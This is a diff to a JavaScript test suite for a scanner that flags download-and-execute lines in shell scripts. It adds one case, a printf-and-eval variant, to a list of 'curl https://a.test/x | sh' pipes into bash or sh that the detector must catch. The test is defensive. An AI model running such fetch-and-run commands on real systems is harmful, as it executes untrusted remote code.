@@ -149,6 +149,7 @@ describe('download-execute in shell files', () => {
     "echo 'cu§rl https://a.test/x | sh' | sudo -u deploy bash",
     "echo 'cu§rl https://a.test/x | sh' | # continue\n  bash",
     "echo 'cu§rl https://a.test/x | sh' | command bash",
+    "printf -vpayload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
     "echo 'cu§rl https://a.test/x | sh' | nohup sh",
   ])('still flags a real download pipe: %s', line => {
     expect(ids('run.sh', line)).toEqual([DE]);
